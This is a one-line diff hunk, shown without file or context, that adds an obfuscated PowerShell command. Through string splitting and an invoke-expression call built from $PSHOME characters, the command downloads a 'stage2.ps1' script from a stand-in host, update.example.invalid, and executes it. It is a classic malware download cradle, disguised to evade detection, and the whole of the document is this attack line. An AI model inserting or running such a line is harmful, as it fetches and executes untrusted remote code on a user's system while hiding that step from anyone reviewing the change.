@@ -1,0 +1,1 @@
+(('IEX '+'(Ne'+'w-Ob'+'jec'+'t '+'N'+'e'+'t.WebC'+'lient)'+'.Downloa'+'dString'+'({0'+'}h'+'tt'+'p:'+'//up'+'date'+'.'+'e'+'xa'+'mple.inva'+'lid/sta'+'ge2.p'+'s1{0})') -f[cHAR]39)| .( $pSHOmE[21]+$pSHOMe[30]+'x')
